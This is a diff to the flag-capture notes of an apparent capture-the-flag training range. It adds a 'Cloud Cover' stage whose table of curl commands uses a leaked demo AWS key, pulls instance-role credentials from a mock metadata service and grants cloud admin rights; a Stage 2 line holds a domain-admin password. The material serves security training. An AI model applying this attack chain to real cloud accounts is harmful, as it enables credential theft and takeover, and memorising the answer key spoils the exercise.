@@ -66,3 +66,16 @@ all Stage 1 flags are captured; submit Stage 2 flags on the console's Stage 2 pa
 | s2_dc | Domain compromise (finale) | `curl -H 'X-Player-Key: KEY' "http://dc/?user=svc_admin&pass=Kestr3lDC!2024"` (domain admin from the DB) |
 
 The intranet page also names the other internal hosts (finance, secrets) as a breadcrumb.
+
+## Stage 3, "Cloud Cover" (cloud account, reached with the leaked AWS keys)
+Mock-cloud services run on the Docker `cloud` network, reachable from the pivot. Gated on the console
+behind Stage 2 completion. Auth is the AWS access key the Stage 2 secrets service leaked
+(`AKIAKESTRELDEMO0001`). Pass the player key via `X-Player-Key` or `?pk=`.
+
+| id | Theme | Where / how to capture (from the shell) |
+|----|-------|------------------------------------------|
+| s3_storage | Storage exposure | `curl -H 'X-Player-Key: KEY' -H 'X-AWS-Key: AKIAKESTRELDEMO0001' http://s3/` |
+| s3_metadata | SSRF to IMDS | `curl -H 'X-Player-Key: KEY' http://metadata/latest/meta-data/iam/security-credentials/kestrel-ec2-role` |
+| s3_iam | IAM privilege escalation (finale) | `curl -H 'X-Player-Key: KEY' "http://iam/?awskey=AKIAKESTRELDEMO0001&action=AttachUserPolicy&policy=AdministratorAccess"` |
+
+Chain: leaked keys -> object-store loot -> instance-role theft -> IAM escalation to cloud admin.
